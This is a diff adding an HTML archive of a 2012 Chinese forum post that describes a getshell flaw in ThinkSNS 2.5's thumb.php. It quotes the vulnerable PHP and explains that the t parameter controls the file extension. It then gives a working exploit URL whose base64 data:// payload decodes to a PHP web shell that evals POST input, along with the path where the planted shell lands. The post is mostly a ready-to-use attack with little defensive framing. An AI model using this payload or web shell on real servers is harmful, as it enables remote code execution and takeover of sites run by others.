@@ -1,0 +1,210 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Thinksns 2.5 getshell</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Thinksns 2.5 getshell</h1>
+
+<div class="meta">
+
+作者：Cond0r
+
+<br>
+
+发布时间：2012-06-30 21:47:26
+
+<br>
+
+浏览：6417
+
+&nbsp;&nbsp;
+
+评论：35
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Thinksns 2.5 getshell</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-06-30 21:47:26</span>
+<span class="meta_comments"><a href="articles-20463.html#comments">35</a></span>
+                        <span class="meta_author"><a href="members-profile-5210.html" title="Cond0r" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Cond0r</a></span>
+                        <span class="meta_eyes">6417</span>
+                        <span class="meta_thumbs_up">6</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+根目录 thumb.php <br>
+看代码<div id="code0"><pre><code class="php">&lt;?php<br>
+/*<br>
+ * 自动缩略图 参数 url|w|h|type="cut/full"|mark="text/image|r"<br>
+ * thumb.php?url=/thinksns/data/userface/000/00/00/41_middle_face.jpg?1247718988&amp;w=20&amp;h=20<br>
+*/<br>
+error_reporting(0);<br>
+set_time_limit(30);<br>
+$biggest_memory_limit&nbsp; &nbsp; &nbsp; &nbsp; =&nbsp; &nbsp; &nbsp; &nbsp; 256; //单位M，后缀不要加M<br>
+//全局定义文件<br>
+//require 'define.inc.php';<br>
+<br>
+//临时目录<br>
+$tempDir&nbsp; &nbsp; &nbsp; &nbsp; =&nbsp; &nbsp; &nbsp; &nbsp; "./data/thumb_temp/";<br>
+checkDir($tempDir);<br>
+<br>
+//分析URL<br>
+$url = urldecode($_GET['url']);<br>
+$url = preg_replace('/(.*)\?(.*)$/','$1',$url);<br>
+<br>
+//XSS脚本攻击探测<br>
+//include THINK_PATH.'/Vendor/xss.php';<br>
+//DetectXSS($url);<br>
+<br>
+//2009-10-7 修改 将本地图片修改成相对地址，避免file_get_contents不能读取远程文件时出错（可修改php.ini&nbsp;&nbsp;设置 allow_fopen_url 为 true）<br>
+//$url =&nbsp;&nbsp;str_ireplace(SITE_URL,'.',$url);<br>
+if(file_exists($url)){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $url&nbsp; &nbsp; &nbsp; &nbsp; =&nbsp; &nbsp; &nbsp; &nbsp; $url;<br>
+}elseif($result&nbsp; &nbsp; &nbsp; &nbsp; =&nbsp; &nbsp; &nbsp; &nbsp; GrabImage($url,$tempDir)){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $url&nbsp; &nbsp; &nbsp; &nbsp; =&nbsp; &nbsp; &nbsp; &nbsp; $result;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $grab_temp_file&nbsp; &nbsp; &nbsp; &nbsp; =&nbsp; &nbsp; &nbsp; &nbsp; $result;<br>
+}else{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $url&nbsp; &nbsp; &nbsp; &nbsp; =&nbsp; &nbsp; &nbsp; &nbsp; "./public/images/nopic.jpg";<br>
+}<br>
+<br>
+//解析参数<br>
+$w = $_GET['w']?$_GET['w']:'100';&nbsp; &nbsp; &nbsp; &nbsp; //宽度<br>
+$h = $_GET['h']?$_GET['h']:'100';&nbsp; &nbsp; &nbsp; &nbsp; //高度<br>
+$t = $_GET['t']?$_GET['t']:'c';&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //是否切割<br>
+$r = $_GET['r']?'1':'0';&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; //是否覆盖<br>
+<br>
+<br>
+<br>
+//目录名hash<br>
+$fileHash&nbsp; &nbsp; &nbsp; &nbsp; =&nbsp; &nbsp; &nbsp; &nbsp; md5($url.$w.$h);<br>
+$hashPath&nbsp; &nbsp; &nbsp; &nbsp; =&nbsp; &nbsp; &nbsp; &nbsp; substr($fileHash,0,2).'/'.substr($fileHash,2,2).'/';//文件名和目录 第一个目录是md5之后的前俩位，第二个目录是3，4位<br>
+<br>
+//缩图目录<br>
+$thumbDir&nbsp; &nbsp; &nbsp; &nbsp; =&nbsp; &nbsp; &nbsp; &nbsp; "./data/thumb/".$hashPath;<br>
+checkDir($thumbDir);<br>
+<br>
+$tempFile&nbsp; &nbsp; &nbsp; &nbsp; =&nbsp; &nbsp; &nbsp; &nbsp; $tempDir.$fileHash.'.'.$sourceInfo['type'];<br>
+$thumbFile&nbsp; &nbsp; &nbsp; &nbsp; =&nbsp; &nbsp; &nbsp; &nbsp; $thumbDir.$fileHash."_".$w."_".$h."_".$t.'.'.$sourceInfo['type']; //文件名的设置，w h t都是可控制的。。 sourceinfo未定义过所以为空 Ps:在windows里 创建1.php.的文件 最后一个.会被忽略。。so 控制t=1.php 即可，windows<br>
+<br>
+$img&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; =&nbsp; &nbsp; &nbsp; &nbsp; new Image();<br>
+.....<br>
+<br>
+//不存在输出<br>
+if(copy($url,$tempFile)){ //复制文件到temp..<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; .....<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if($info[0]&lt;=$w &amp;&amp; $info[1]&lt;=$h){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; copy($tempFile,$thumbFile); //复制到最终<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $img-&gt;showImg($thumbFile,'',$info[0],$info[1]);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; unlink($tempFile);//删除零时<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; unlink($grab_temp_file);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; exit;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }else{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+?&gt;</code></pre></div>exp:xxx.xxxx/thumb.php?url=data://text/plain;base64,PD9waHAgaWYoJF9QT1NUW2NdKXtldmFsKCRfUE9TVFtjXSk7fWVsc2V7cGhwaW5mbygpO30/Pg==&amp;w=&amp;t=.php&amp;r=1<br>
+shell:xxx.xxxx/data/thumb/44/ed/44ed1732a7e550e7a8874943fc774bad_100_100_.php<br>
+测试。。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1206/1206302146606b0fee8b251ccb.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1206/1206302146606b0fee8b251ccb.png" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/52/10_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5210.html"><span class="gif_rain" style="color: #FF0478; text-shadow: 2px 2px 5px #007CFF; font-weight: 800;">Cond0r</span></a><span class="posts">136篇文章</span><span class="posts">1277篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
